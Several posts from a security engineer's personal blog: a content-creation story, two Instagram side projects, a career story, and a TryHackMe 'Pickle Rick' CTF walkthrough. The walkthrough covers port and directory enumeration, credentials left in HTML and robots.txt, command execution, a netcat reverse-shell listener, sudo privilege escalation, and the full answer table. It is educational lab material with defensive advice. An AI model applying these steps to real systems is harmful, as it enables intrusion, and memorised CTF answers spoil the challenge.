@@ -1,0 +1,1034 @@
+Cybersecurity researcher and enthusiast, currently working as a Security Engineer at Welford Systems. Focused on ethical hacking, penetration testing, application security, and identity systems.
+
+# Aathil Ducky: My Content Creation Journey from Social Anxiety to Confidence
+Canonical: https://aathilducky.com/blog/aathil-ducky-my-content-creation-journey-from-social-anxiety-to-confidence
+
+There was a time when I felt nervous even about uploading a profile picture. Posting a WhatsApp status or sharing a simple photo on Instagram was something I would hesitate to do. And now, here I am, recording videos with my own face and sharing them on social media.
+
+I'm Aathil Ducky, and this is the story of how I started creating tech content, took a break, and eventually came back to content creation with more confidence.
+
+## Where It All Started — 2022
+
+My content creation journey began in 2022. Back then, I was a very shy person, and I struggled a lot with social anxiety. Even the thought of posting something on social media made me nervous.
+
+But I was interested in programming and ethical hacking, and I wanted to share what I knew. So I decided to start a YouTube channel without showing my face.
+
+I started with web development. I would write some code, record my screen, show the final result, and explain how to build it. That was how I made my first videos.
+
+Later, I moved into cybersecurity and ethical hacking content. I started creating Capture the Flag (CTF) walkthroughs for TryHackMe, Hack The Box, and VulnHub. I recorded how I solved challenges and vulnerable machines and explained the process to my viewers.
+
+As I continued, I also started sharing cybersecurity topics, useful learning resources, and other things related to the field.
+
+## Growing a Faceless YouTube Channel to 3,000+ Subscribers
+
+Throughout this period, my YouTube channel remained completely faceless. I was sharing my knowledge with people on the internet, but I was still nervous about showing my face.
+
+Despite that, I managed to grow my channel to more than 3,000 subscribers. Looking back, that milestone means a lot to me, especially considering how shy I was when I started.
+
+Eventually, I discontinued my content creation on YouTube. Even after having more than 3,000 subscribers, I still felt anxious about posting something as simple as a WhatsApp status.
+
+## August 24, 2026 — The Day I Started Again
+
+August 24, 2026, is a date I want to remember. That's the day I started my content creation journey on Instagram.
+
+This time, I decided to do something I had been afraid of for years: create videos with my own face.
+
+Before that day, I was still nervous about posting WhatsApp statuses and sharing things on social media. But I decided to work on that fear instead of continuing to procrastinate.
+
+I started recording videos, showing my face, and publishing them. It was a big personal change for me. The same person who used to hesitate before uploading a profile picture was now creating videos for people to watch.
+
+## What I Create Today
+
+Today, I'm creating and posting tech content regularly on Instagram. I explain cybersecurity concepts, talk about programming and ethical hacking, and share useful technology and learning resources.
+
+What makes this part of my journey special is that I'm no longer hiding behind a faceless channel. I'm sharing what I know while showing up as myself.
+
+I've come a long way from the person who was nervous about posting a WhatsApp status. Now I feel comfortable creating and sharing my own videos on social media.
+
+## My Biggest Regret: Not Starting Earlier
+
+Now that I'm creating content, there's one thing I genuinely regret. I wish I had started making videos with my face much earlier.
+
+For years, I let my fear and social anxiety hold me back. Looking at myself now, I wish I had worked on that fear sooner rather than putting things off.
+
+I'm grateful that I finally decided to do it in 2026. I've overcome much of the fear I used to have about posting on social media, and I can now share my videos with confidence.
+
+## My Goal for the End of 2026
+
+I've set myself a personal target: to reach more than 5,000 followers on Instagram by the end of 2026.
+
+I want to keep creating tech videos, explaining cybersecurity and programming concepts, and sharing useful resources with others.
+
+## Why I'm Grateful for 2026
+
+I'm genuinely grateful for this year. For me, 2026 is the year I finally faced the fear that had been holding me back from showing up on social media.
+
+From starting a faceless YouTube channel in 2022 and growing it to more than 3,000 subscribers, to creating videos with my own face on Instagram in 2026, this journey has been a personal achievement.
+
+I'm documenting this story on my website so that I can look back at where I started, how far I've come, and what I was working towards at this point in my life.
+
+— Aathil Ducky
+
+
+# I Turned My Hometown Into a 3D Game With My Instagram Followers
+Canonical: https://aathilducky.com/blog/kinniya-3d-game-instagram-followers
+
+# I Turned My Hometown Into a 3D Game With My Instagram Followers
+
+I wanted to build something fun for Instagram. As a tech content creator, I was looking for a project that would encourage people to interact with my content rather than just watch another video and scroll past it.
+
+Then I had a random idea. What if I recreated my hometown, Kinniya, as a 3D city and made my Instagram followers the people living in it?
+
+That's where this whole project started.
+
+You can explore the project here: [followers.aathilducky.com](http://followers.aathilducky.com/).
+
+## Building a 3D Version of Kinniya
+
+I wanted the city to look familiar to people from my hometown. Instead of creating a completely fictional city, I decided to use the actual road layout of Kinniya.
+
+I used Next.js for the web application, Three.js to build the 3D environment, and Leaflet.js to work with the map and real-world road layout. I also included the Kinniya Bridge in the city.
+
+I built the project with Codex, and yes, I burned a lot of tokens getting everything together.
+
+### Tech stack
+
+| Technology | Purpose |
+| --- | --- |
+| Next.js | Web application |
+| Three.js | 3D buildings, environment and characters |
+| Leaflet.js | Map and real-world road layout |
+| OpenAI Codex | AI-assisted development |
+
+## Turning My Instagram Followers Into NPCs
+
+The city was only half of the idea. The interesting part was deciding who would live in it.
+
+I took my Instagram data and imported my followers into the web application. Each follower became an NPC (non-player character) living in the city, with a different appearance.
+
+I didn't want them to just stand around. I wanted them to behave like people in a real town. They walk around, talk to each other, laugh, fight, visit shops and buy things. Some drive cars, while others drive buses and other vehicles.
+
+You can even watch their conversations and see what they are talking about.
+
+Seeing my own Instagram followers living their virtual lives in a 3D version of Kinniya was probably my favourite part of building this project.
+
+## Posting the Project on Instagram
+
+Once I had the city working, I posted a video about it on Instagram. The response was much better than I expected.
+
+People started commenting, interacting with the video and following my account. As someone still relatively new to content creation, seeing that level of engagement made me really happy.
+
+But the funniest part was what happened next.
+
+## My Followers Started Requesting Their Own Characters
+
+People didn't just want to be part of the city. They wanted to customise how they looked in it.
+
+Some asked me to turn them into Iron Man. Others wanted to become Superman or Arthur Morgan from *Red Dead Redemption 2*. One person even asked me to make their character look like Mahinda Rajapaksa. That one made me laugh.
+
+I decided to fulfil their requests, customise their NPCs and post another video. That video brought in even more views, comments and followers.
+
+At this point, the project was no longer just something I was building for myself. My followers were actively contributing ideas and becoming part of it.
+
+## From a 3D City to a Playable Game
+
+After the character customisation video, some followers suggested that I turn the city into a game. So I decided to give it a try.
+
+I kept the same 3D city and the NPC characters based on my Instagram followers, but introduced a fictional vehicle-combat game mode.
+
+The concept was simple: when the game starts, the player gets a car with a mounted weapon. The objective is to eliminate all the virtual NPC opponents to win the game.
+
+Of course, I didn't want to make it too easy. The NPC opponents also have weapons and vehicles, and they chase the player and fight back.
+
+It was a silly, fictional game mode that I made purely for fun and for my Instagram videos.
+
+## Over 1,000 New Followers From One Project
+
+I gained over **1,000 Instagram followers** from this project alone. For someone who is still finding their way as a content creator, that was a big moment for me.
+
+What started as an idea to get more engagement turned into a 3D recreation of my hometown, a city populated by my followers, a collection of customised characters and eventually a playable game.
+
+I never planned all of that at the beginning. A lot of it happened because people kept suggesting new ideas in the comments, and I kept building them.
+
+That's what made this project so much fun for me. I wasn't just creating content for my followers anymore. I was creating something with them.
+
+
+# I Built an Instagram Unfollow Tracker to Find Out Who Unfollowed Me
+Canonical: https://aathilducky.com/blog/i-built-an-instagram-unfollow-tracker-to-find-out-who-unfollowed-me
+
+# I Built an Instagram Unfollow Tracker to Find Out Who Unfollowed Me
+
+I'm a cybersecurity researcher and ethical hacker with two years of experience in web development. I recently started creating tech-related content on Instagram, and things have been going quite well. My videos are getting more views, I'm reaching more people, and my account is gradually growing.
+
+But there's something I keep noticing. Almost every day, I lose a few followers. Sometimes, it's even my own friends and family.
+
+So naturally, I got curious. **Who are the black sheep?** 😂
+
+I wanted to know who unfollowed me and which of the people I follow don't follow me back. Since I have a background in web development, I decided to build my own tool for it.
+
+## Building my own Instagram unfollow tracker
+
+I built a desktop application using three technologies:
+
+| Technology | Purpose |
+| --- | --- |
+| React.js | User interface |
+| Electron | Cross-platform desktop application |
+| SQLite | Storing follower data and tracking history |
+
+I also built the application for **Windows, macOS and Linux**, so it isn't limited to a single operating system.
+
+## How the application works
+
+The application uses the followers and following data exported directly from Instagram. The process is pretty simple:
+
+- Open Instagram and go to **Settings**.
+
+- Search for **Export your information**.
+
+- Select only the **Followers and following** data.
+
+- Export the selected information.
+
+- Import the downloaded data into my desktop application.
+
+I can repeat this process every week. The application compares the imported data with previous records, allowing me to see what has changed since my last import.
+
+## What I can track
+
+### Who unfollowed me?
+
+By comparing my previous followers list with the latest one, I can identify accounts that are no longer following me.
+
+### Who unfollowed me and followed me again?
+
+This was something I also wanted to track. If someone unfollows me and later follows me again, I can keep track of those changes and see how many times they have unfollowed me across my recorded imports.
+
+### Who doesn't follow me back?
+
+There are people I follow on Instagram, but do they follow me back? The application compares my followers and following lists to find those accounts.
+
+> The tracking is based on the data I import. If someone follows and unfollows me between two imports, that activity may not be captured.
+
+## GitHub repository
+
+I've shared the project on GitHub. If you're curious about how I built it or want to explore the code, you can find it here:
+
+**[Instagram Unfollow Tracking — GitHub](https://github.com/AATHILDUCKY/instagram-unfollow-tracking)**
+
+You can also clone the repository:
+
+</>bash
+
+```hljs
+git clone https://github.com/AATHILDUCKY/instagram-unfollow-tracking.git
+```
+
+## Final thoughts
+
+This project started with a simple question about my own Instagram account. Instead of manually checking my followers every week, I now have an application that helps me keep track of those changes.
+
+And yes, I finally have a way to find out who the black sheep are. 😂
+
+
+# TryHackMe Pickle Rick Walkthrough – From Recon to Root
+Canonical: https://aathilducky.com/blog/tryhackme-pickle-rick-walkthrough-from-recon-to-root
+
+TryHackMe Pickle Rick Walkthrough – From Recon to Root
+
+*By Aathil Ducky | November 15, 2026*
+
+Sometimes, compromising an entire system doesn't require a sophisticated exploit. A few exposed credentials, an insecure web application and a misconfigured permission can be enough.
+
+Today, I completed **Pickle Rick**, a beginner-friendly Capture the Flag (CTF) challenge on TryHackMe inspired by the Rick and Morty animated series.
+
+In this write-up, I'll explain how I approached the challenge, discovered exposed services, enumerated the web application, obtained a reverse shell and eventually gained root access.
+
+## 01. Challenge Overview
+
+Pickle Rick is a Linux-based CTF challenge where the objective is to discover three secret ingredients that Rick needs to transform himself back into a human.
+
+| Property | Details |
+| --- | --- |
+| Platform | TryHackMe |
+| Room | Pickle Rick |
+| Difficulty | Easy |
+| Operating system | Linux |
+| Category | Web Exploitation |
+| Objective | Discover three secret ingredients |
+
+**Challenge:** [TryHackMe – Pickle Rick](https://tryhackme.com/room/picklerick)
+
+> Disclaimer: All security testing described in this article was conducted within an authorised TryHackMe lab environment for educational purposes.
+
+## 02. Tools Used
+
+Throughout this challenge, I used the following tools:
+
+- **RustScan** — Fast TCP port discovery.
+
+- **Nmap** — Service and version detection.
+
+- **Gobuster** — Web directory and file enumeration.
+
+- **SecLists** — Wordlists for content discovery.
+
+- **Browser Developer Tools** — HTML source code inspection.
+
+- **Python 3** — Reverse shell execution.
+
+- **Netcat** — Receiving the reverse shell connection.
+
+- **Linux Commands** — System enumeration and privilege escalation.
+
+## 03. Network Reconnaissance Using RustScan
+
+Whenever I start a CTF challenge, my first objective is to understand the target's attack surface.
+
+Instead of immediately performing a detailed Nmap scan, I used RustScan to quickly identify open TCP ports.
+
+RustScan is a fast port scanner written in Rust that can discover open ports and integrate with Nmap for further analysis.
+
+### Command
+
+</>bash
+
+```hljs
+rustscan -a 10.49.144.73
+```
+
+### Scan Results
+
+</>Plain text
+
+```hljs
+Open 10.49.144.73:22
+Open 10.49.144.73:80
+```
+
+The scan discovered two open ports.
+
+| Port | Protocol | Common Service |
+| --- | --- | --- |
+| 22 | TCP | SSH |
+| 80 | TCP | HTTP |
+
+Port 80 immediately caught my attention because it indicated that a web application was running on the target machine.
+
+At this stage, I recorded both ports in my CTF notes.
+
+## 04. Service Enumeration Using Nmap
+
+Now that I knew which ports were open, I used Nmap to identify the services and their versions.
+
+Scanning only the previously discovered ports allowed me to focus my enumeration.
+
+### Command
+
+</>bash
+
+```hljs
+nmap -sV -vvvv -p 22,80 10.49.144.73
+```
+
+### Understanding the Command
+
+| Option | Description |
+| --- | --- |
+| -sV | Detect service versions |
+| -vvvv | Increase output verbosity |
+| -p 22,80 | Scan only ports 22 and 80 |
+
+### Scan Results
+
+</>Plain text
+
+```hljs
+PORT   STATE SERVICE REASON  VERSION
+22/tcp open  ssh     syn-ack OpenSSH 8.2p1 Ubuntu 4ubuntu0.11
+80/tcp open  http    syn-ack Apache httpd 2.4.41 ((Ubuntu))
+
+Service Info: OS: Linux;
+CPE: cpe:/o:linux:linux_kernel
+```
+
+Based on the results, I identified:
+
+- OpenSSH 8.2p1
+
+- Apache HTTP Server 2.4.41
+
+- An Ubuntu-based Linux environment
+
+Rather than immediately searching for exploits associated with these software versions, I decided to investigate the web application first.
+
+An exposed service or an older version does not automatically mean that a vulnerability exists.
+
+> **Lab note:** My recorded network scans used `10.49.144.73`, while the subsequent web enumeration used `10.48.155.180`. TryHackMe lab addresses may change between deployments. Always use the IP address assigned to your active machine.
+
+## 05. Web Directory Enumeration Using Gobuster
+
+After identifying the Apache web server, I started enumerating its directories and files.
+
+Web applications often contain resources that are not directly linked from their homepages. These could include administrative panels, configuration files, development resources or login pages.
+
+To discover these resources, I used Gobuster with the SecLists common wordlist.
+
+### Command
+
+</>bash
+
+```hljs
+gobuster dir \
+-u http://10.48.155.180/ \
+-w /usr/share/wordlists/SecLists/Discovery/Web-Content/common.txt \
+-x php
+```
+
+### Understanding the Command
+
+| Option | Description |
+| --- | --- |
+| dir | Directory and file enumeration mode |
+| -u | Target URL |
+| -w | Wordlist location |
+| -x php | Include PHP file extensions |
+
+### Enumeration Results
+
+</>Plain text
+
+```hljs
+.hta            (Status: 403)
+.htaccess       (Status: 403)
+.hta.php        (Status: 403)
+.htpasswd       (Status: 403)
+.htaccess.php   (Status: 403)
+.htpasswd.php   (Status: 403)
+
+assets          (Status: 301) [--> /assets/]
+denied.php      (Status: 302) [--> /login.php]
+index.html      (Status: 200)
+login.php       (Status: 200)
+portal.php      (Status: 302) [--> /login.php]
+robots.txt      (Status: 200)
+server-status   (Status: 403)
+
+Progress: 9504 / 9504 (100.00%)
+```
+
+Understanding HTTP status codes is important during web enumeration.
+
+| Status | Meaning |
+| --- | --- |
+| 200 | Successful response |
+| 301 | Permanent redirect |
+| 302 | Temporary redirect |
+| 403 | Forbidden |
+
+The most interesting resources were:
+
+</>Plain text
+
+```hljs
+/login.php
+/portal.php
+/robots.txt
+```
+
+The login page provided a potential entry point, while `robots.txt` was another resource worth investigating.
+
+## 06. Inspecting the HTML Source Code
+
+Before attempting to authenticate, I decided to inspect the website's HTML source code.
+
+This is a simple but important step that beginners sometimes overlook. Developers may accidentally leave comments, internal references or sensitive information inside frontend source code.
+
+After inspecting the page, I discovered a username:
+
+</>Plain text
+
+```hljs
+Username: R1ckRul3s
+```
+
+This was my first credential-related finding.
+
+However, I still needed a password.
+
+## 07. Discovering the Password in robots.txt
+
+From the Gobuster results, I already knew that a `robots.txt` file was available.
+
+I opened the following URL:
+
+</>Plain text
+
+```hljs
+http://10.48.155.180/robots.txt
+```
+
+The file contained:
+
+</>Plain text
+
+```hljs
+Wubbalubbadubdub
+```
+
+This looked like a potential password.
+
+I added it to my notes alongside the previously discovered username.
+
+### Collected Credentials
+
+</>Plain text
+
+```hljs
+Username: R1ckRul3s
+Password: Wubbalubbadubdub
+```
+
+One habit I've developed while completing CTF challenges is documenting everything I discover.
+
+Even if a piece of information doesn't appear useful immediately, it might become important during a later stage of the challenge.
+
+Never assume that you will remember every detail.
+
+## 08. Accessing the Login Portal
+
+Using the credentials collected from the HTML source code and `robots.txt`, I navigated to the discovered login page.
+
+</>Plain text
+
+```hljs
+http://10.48.155.180/login.php
+```
+
+![Screenshot From 2026-11-15 23-34-30](/media/b68b6e4b-c2eb-4c50-8809-68bd8bbaa3a9)
+
+I entered the credentials and successfully authenticated.
+
+After logging in, I discovered a command panel that allowed me to execute operating system commands.
+
+This was an important turning point in the challenge. I had moved from passive enumeration to interacting with the underlying operating system through the web application.
+
+## 09. Testing Command Execution
+
+I started by executing a basic Linux command through the command panel.
+
+</>bash
+
+```hljs
+ls
+```
+
+The application returned a list of files.
+
+However, when I attempted to use commands such as `cat` and `less`, I discovered that certain commands were restricted.
+
+This suggested that the application intentionally blocked specific commands.
+
+Instead of repeatedly trying restricted commands, I decided to investigate what other programs were available on the system.
+
+### Checking Python Availability
+
+</>bash
+
+```hljs
+python3 --version
+```
+
+![Screenshot From 2026-11-15 23-42-13](/media/ef41765f-7ea5-4d88-a5e4-3bdf739bb11b)
+
+Python 3 was available on the target machine.
+
+This gave me another way to interact with the operating system beyond the restricted web command panel.
+
+Blocking a few command names is not a reliable security boundary when an application still permits arbitrary execution of other programs.
+
+## 10. Obtaining a Python Reverse Shell
+
+A reverse shell is a connection initiated by a target machine back to another machine, allowing interactive command execution.
+
+Unlike the web command panel, an interactive shell would allow me to navigate the lab machine more comfortably.
+
+In this challenge, my Python-based reverse shell connected back to my local machine on TCP port 9001.
+
+The listener I used was:
+
+</>bash
+
+```hljs
+nc -lvnp 9001
+```
+
+My reverse shell configuration used the following addresses:
+
+</>Plain text
+
+```hljs
+Lab target:  10.48.155.180
+Attacker IP: 192.168.167.109
+Port:        9001
+```
+
+After executing the Python reverse shell through the command panel, I received a connection.
+
+### Connection Evidence
+
+</>Plain text
+
+```hljs
+Listening on 0.0.0.0 9001
+Connection received on 10.48.155.180 38696
+
+$
+```
+
+I now had shell access to the target machine.
+
+## 11. Finding the First Ingredient
+
+After obtaining the reverse shell, I listed the files in the current working directory.
+
+</>bash
+
+```hljs
+ls
+```
+
+### Output
+
+</>Plain text
+
+```hljs
+Sup3rS3cretPickl3Ingred.txt
+clue.txt
+index.html
+portal.php
+assets
+denied.php
+login.php
+robots.txt
+```
+
+One filename immediately stood out:
+
+</>Plain text
+
+```hljs
+Sup3rS3cretPickl3Ingred.txt
+```
+
+I opened the file using:
+
+</>bash
+
+```hljs
+cat Sup3rS3cretPickl3Ingred.txt
+```
+
+### First Ingredient
+
+</>Plain text
+
+```hljs
+mr. meeseek hair
+```
+
+The first ingredient was successfully discovered.
+
+## 12. Linux Privilege Escalation Enumeration
+
+Obtaining shell access does not necessarily mean that we have administrative control over a machine.
+
+Web servers commonly execute under restricted service accounts, such as `www-data`, to minimise the impact of a compromise.
+
+My next objective was to understand what privileges were assigned to the current account.
+
+To check the available sudo permissions, I executed:
+
+</>bash
+
+```hljs
+sudo -l
+```
+
+### Output
+
+</>Plain text
+
+```hljs
+Matching Defaults entries for www-data on ip-10-48-155-180:
+    env_reset, mail_badpass,
+    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User www-data may run the following commands on ip-10-48-155-180:
+    (ALL) NOPASSWD: ALL
+```
+
+This was the most significant privilege misconfiguration I discovered during the challenge.
+
+### Understanding the Sudo Misconfiguration
+
+</>Plain text
+
+```hljs
+(ALL) NOPASSWD: ALL
+```
+
+| Component | Meaning |
+| --- | --- |
+| (ALL) | Commands can run as any permitted user |
+| NOPASSWD | Password authentication is not required |
+| ALL | All commands are permitted |
+
+The web server's service account had unrestricted passwordless sudo permissions.
+
+This completely undermined the principle of least privilege. A compromise of the web application could therefore lead to a compromise of the entire operating system.
+
+## 13. Obtaining Root Access
+
+Using the misconfigured sudo permissions within the lab, I obtained a root shell.
+
+I verified the current user:
+
+</>bash
+
+```hljs
+whoami
+```
+
+### Output
+
+</>Plain text
+
+```hljs
+root
+```
+
+My terminal now displayed:
+
+</>Plain text
+
+```hljs
+root@ip-10-48-155-180:/var/www/html#
+```
+
+At this point, I had successfully demonstrated full administrative access to the CTF machine.
+
+There was no need for a kernel exploit or a sophisticated privilege escalation technique. The insecure sudo configuration was sufficient.
+
+## 14. Finding the Third Ingredient
+
+Since I had obtained root access, I decided to inspect the root user's home directory.
+
+</>bash
+
+```hljs
+cd /root
+ls
+```
+
+### Output
+
+</>Plain text
+
+```hljs
+3rd.txt
+snap
+```
+
+I opened the ingredient file:
+
+</>bash
+
+```hljs
+cat 3rd.txt
+```
+
+### Third Ingredient
+
+</>Plain text
+
+```hljs
+3rd ingredients: fleeb juice
+```
+
+I had now discovered two of the three required ingredients.
+
+## 15. Finding the Second Ingredient
+
+Finally, I investigated the home directories of other users.
+
+</>bash
+
+```hljs
+cd /home
+ls
+```
+
+### Output
+
+</>Plain text
+
+```hljs
+rick
+ubuntu
+```
+
+I navigated into Rick's home directory.
+
+</>bash
+
+```hljs
+cd rick
+ls
+```
+
+### Output
+
+</>Plain text
+
+```hljs
+'second ingredients'
+```
+
+My original command for reading the file was:
+
+</>bash
+
+```hljs
+cat *
+```
+
+A more precise way to read this particular file is:
+
+</>bash
+
+```hljs
+cat "second ingredients"
+```
+
+### Second Ingredient
+
+</>Plain text
+
+```hljs
+1 jerry tear
+```
+
+With this final discovery, I had successfully collected all three ingredients.
+
+## 16. Challenge Answers
+
+**Spoiler alert:** The following table contains all three challenge answers.
+
+| Ingredient | Answer |
+| --- | --- |
+| First ingredient | mr. meeseek hair |
+| Second ingredient | 1 jerry tear |
+| Third ingredient | fleeb juice |
+
+**Challenge completed successfully.**
+
+## 17. Attack Methodology
+
+The complete methodology I followed during this challenge was:
+
+</>Plain text
+
+```hljs
+Network Reconnaissance
+         |
+         v
+Port Discovery - RustScan
+         |
+         v
+Service Enumeration - Nmap
+         |
+         v
+Web Enumeration - Gobuster
+         |
+         v
+Credential Discovery
+         |
+         v
+Authenticated Command Execution
+         |
+         v
+Reverse Shell Access
+         |
+         v
+Sudo Permission Enumeration
+         |
+         v
+Root Access
+         |
+         v
+Challenge Completed
+```
+
+Each stage provided information that helped me progress to the next stage.
+
+## 18. Security Vulnerabilities Identified
+
+Although Pickle Rick is an intentionally vulnerable CTF machine, the security weaknesses demonstrated in this challenge are relevant to real-world applications.
+
+| Security weakness | Potential impact |
+| --- | --- |
+| Username exposed in HTML | Information disclosure |
+| Password exposed in robots.txt | Credential compromise |
+| Insecure web command panel | Remote command execution |
+| Ineffective command restrictions | Unrestricted system interaction |
+| Excessive sudo permissions | Privilege escalation |
+| Unrestricted privileged access | Complete system compromise |
+
+The most important observation is that multiple security weaknesses were chained together to compromise the entire machine.
+
+## 19. How These Vulnerabilities Can Be Prevented
+
+From a defensive security perspective, organisations should implement the following controls:
+
+- Never store credentials in HTML comments or frontend source code.
+
+- Never use `robots.txt` to protect sensitive information.
+
+- Avoid exposing operating system command execution through web applications.
+
+- Replace shell commands with safer application APIs whenever possible.
+
+- Use strict input validation where external command execution is unavoidable.
+
+- Run web applications under dedicated, restricted service accounts.
+
+- Remove unrestricted sudo permissions from application service accounts.
+
+- Restrict and monitor unexpected outbound network connections.
+
+- Monitor authentication events and abnormal process execution.
+
+- Enforce the principle of least privilege.
+
+Security should be implemented at multiple layers so that a single compromised component does not result in complete system compromise.
+
+## 20. What I Learned
+
+This challenge reinforced several important lessons about penetration testing.
+
+First, enumeration is one of the most important parts of any security assessment. Identifying open services, discovering hidden resources and collecting information can be more valuable than immediately searching for exploits.
+
+Second, documentation matters. Recording usernames, passwords, file paths, command outputs and other findings makes it easier to connect information discovered at different stages.
+
+Finally, misconfigurations can be just as dangerous as software vulnerabilities. In this challenge, excessive sudo permissions were enough to turn web application access into complete administrative control.
+
+## Conclusion
+
+Pickle Rick is an excellent CTF challenge for anyone starting their ethical hacking and penetration testing journey.
+
+It covers several essential cybersecurity concepts, including network reconnaissance, web enumeration, credential discovery, remote command execution and Linux privilege escalation.
+
+What I enjoyed most about this challenge was that it demonstrated the importance of understanding how individual security weaknesses can be combined.
+
+Hacking is not just about knowing tools or executing commands. It's about understanding systems, asking the right questions and connecting the information you discover.
+
+Keep learning. Keep exploring. Keep hacking ethically.
+
+— **Aathil Ducky**
+
+[www.aathilducky.com](https://aathilducky.com)
+
+## References
+
+- [TryHackMe – Pickle Rick](https://tryhackme.com/room/picklerick)
+
+- [RustScan – Official Repository](https://github.com/bee-san/RustScan)
+
+- [Nmap – Service and Version Detection](https://nmap.org/book/man-version-detection.html)
+
+- [Gobuster – Official Repository](https://github.com/OJ/gobuster)
+
+- [SecLists – Security Testing Wordlists](https://github.com/danielmiessler/SecLists)
+
+- [OWASP – OS Command Injection Prevention](https://cheatsheetseries.owasp.org/cheatsheets/OS_Command_Injection_Defense_Cheat_Sheet.html)
+
+- [MDN – Robots.txt Security](https://developer.mozilla.org/en-US/docs/Web/Security/Practical_implementation_guides/Robots_txt)
+
+
+# From Building Websites to Finding Bugs: My Journey Into Cybersecurity
+Canonical: https://aathilducky.com/blog/from-building-websites-to-finding-bugs-my-journey-into-cybersecurity
+
+# From Building Websites to Finding Bugs: My Journey Into Cybersecurity
+
+Hi, I'm **Aathil Ahamed**, and online I go by **Aathil Ducky**.
+
+I started with web development, became curious about how websites could be hacked, and eventually found my way into cybersecurity. This is the story of how it happened.
+
+## It started with web development
+
+My tech journey began in **2020**, after I finished my A-levels.
+
+I started learning **HTML, CSS, and JavaScript** because I wanted to build websites. At first, I was just trying to understand how things worked. Then I moved on to **MySQL** and started creating my own websites and experimenting with web applications.
+
+The more I built, the more I wanted to learn. I liked taking an idea, writing code, and seeing it work in a browser. I also enjoyed finding different ways to solve problems through programming.
+
+## How I discovered ethical hacking
+
+Later, I came across something new to me: **hacking and bug bounty hunting**.
+
+I started reading about [HackerOne](https://www.hackerone.com/) and the people finding security vulnerabilities through bug bounty programs. I spent time reading articles and write-ups from bug bounty hunters, trying to understand how they found bugs in web applications.
+
+That got me interested in a different side of technology. Until then, I had mostly focused on *building* websites. Now I wanted to understand how they could have security weaknesses too.
+
+That curiosity led me into **cybersecurity and ethical hacking**.
+
+## Learning by practicing
+
+I learned a lot from online resources, but I didn't want to stop at reading or watching tutorials. I wanted to try things myself.
+
+Some of the platforms I used were:
+
+- **[TryHackMe](https://tryhackme.com/)** — to learn cybersecurity concepts and practice in guided labs.
+
+- **[Hack The Box](https://www.hackthebox.com/)** — to work through hacking challenges and vulnerable machines.
+
+- **[PortSwigger Web Security Academy](https://portswigger.net/web-security)** — to learn about web application vulnerabilities through hands-on labs.
+
+- **[VulnHub](https://www.vulnhub.com/)** — to download vulnerable machines and practice in my local lab.
+
+I also set up vulnerable applications and machines locally so I could practice in my own environment.
+
+I kept exploring web applications, testing what I'd learned, and reading more whenever I came across something I didn't understand. Along the way, I also wrote articles about what I was learning and continued building web applications.
+
+**Building applications and finding bugs became two things I genuinely enjoyed.**
+
+## From learning to real work
+
+I spent **two years working as a web developer**, building websites and improving my programming skills. I also took on freelance work, which I continue to do.
+
+At the same time, my interest in security kept growing. That eventually led me to **Welford Systems**, where I now work as a **Security Engineer**.
+
+My work includes testing **Identity and Access Management (IAM)** and **Identity and Access Governance (IAG)** systems. So far, I've **identified and reported more than 100 vulnerabilities** in the systems I've worked on. I also tracked those issues and followed their progress as they were fixed.
+
+For me, this work connects both sides of my journey: understanding how applications are built and investigating where security problems can appear.
+
+## Why I'm starting this blog
+
+Even while working in cybersecurity, I haven't stopped enjoying programming, researching new things, or building solutions to problems.
+
+Recently, I've also become interested in **content creation**. I want to share more of what I learn and explore, instead of keeping it all to myself.
+
+That's why I'm building my personal website and writing this first blog post.
+
+This space is where I want to share my experiences with **web development, cybersecurity, ethical hacking, and the things I build and learn along the way**.
+
+I started in 2020 by learning how to create a simple website. I didn't expect that interest to lead me into finding security vulnerabilities and working as a security engineer.
+
+I'm still learning, still building, and still exploring.
+
+**Thanks for being here.**
+
+— **Aathil Ducky**
+
+[aathilducky.com](https://aathilducky.com/)
